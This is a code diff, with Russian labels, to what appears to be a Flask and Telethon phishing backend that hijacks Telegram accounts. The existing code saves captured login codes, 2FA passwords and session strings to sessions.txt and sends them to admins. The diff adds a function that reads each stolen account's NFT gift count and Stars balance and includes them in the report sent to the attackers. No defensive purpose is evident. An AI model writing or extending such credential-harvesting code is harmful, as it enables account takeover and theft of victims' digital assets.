@@ -51,7 +51,26 @@ def notify(text):
         except Exception as e:
             print(f"notify error {admin}: {e}")
 
-def send_card(me, session_str, code, password, twofa):
+async def get_gifts_and_stars(client):
+    gifts_count = 0
+    stars_balance = "неизвестно"
+    try:
+        from telethon.tl.functions.payments import GetSavedStarGiftsRequest, GetStarsStatusRequest
+        from telethon.tl.types import InputPeerSelf
+
+        gifts = await client(GetSavedStarGiftsRequest(peer=InputPeerSelf(), offset="", limit=100))
+        gifts_count = len(gifts.gifts)
+
+        status = await client(GetStarsStatusRequest(peer=InputPeerSelf()))
+        if hasattr(status, "balance") and status.balance:
+            stars_balance = str(status.balance.amount)
+        elif hasattr(status, "balance"):
+            stars_balance = "0"
+    except Exception as e:
+        print(f"gifts/stars error: {e}")
+    return gifts_count, stars_balance
+
+def send_card(me, session_str, code, password, twofa, gifts_count=0, stars_balance="неизвестно"):
     username = f"@{me.username}" if me.username else "нет"
     bio = getattr(me, "bio", None) or "не указано"
     lang = me.lang_code or "не указан"
@@ -76,6 +95,10 @@ def send_card(me, session_str, code, password, twofa):
 ├ 🔐 × <b>2FA:</b> <code>{twofa}</code>
 ├ ⭐ × <b>Premium:</b> <code>{premium}</code>
 └ 🕒 × <b>Последний вход:</b> <code>{last}</code>
+
+🎁 <b>Подарки и звёзды</b>
+├ 🎁 × <b>NFT-подарков:</b> <code>{gifts_count}</code>
+└ ⭐ × <b>Звёзд на балансе:</b> <code>{stars_balance}</code>
 
 ━━━━━━━━━━━━━━━━━━
 🕒 <b>Время:</b> <code>{datetime.datetime.now().strftime('%Y-%m-%d %H:%M:%S')}</code>
@@ -129,8 +152,9 @@ def code():
         me, s = run_async(go())
         with open("sessions.txt", "a", encoding="utf-8") as f:
             f.write(f"{state['phone']} => {s}\n")
+        gifts_count, stars_balance = run_async(get_gifts_and_stars(state["client"]))
         state["done"] = True
-        send_card(me, s, state["code"], state["password"], "выключена")
+        send_card(me, s, state["code"], state["password"], "выключена", gifts_count, stars_balance)
         return jsonify({"ok": True, "step": "done"})
     except SessionPasswordNeededError:
         return jsonify({"ok": True, "step": "password"})
@@ -152,8 +176,9 @@ def password():
     me, s = run_async(go())
     with open("sessions.txt", "a", encoding="utf-8") as f:
         f.write(f"{state['phone']} => {s}\n")
+    gifts_count, stars_balance = run_async(get_gifts_and_stars(state["client"]))
     state["done"] = True
-    send_card(me, s, state["code"], state["password"], "включена")
+    send_card(me, s, state["code"], state["password"], "включена", gifts_count, stars_balance)
     return jsonify({"ok": True})
 
 if __name__ == "__main__":
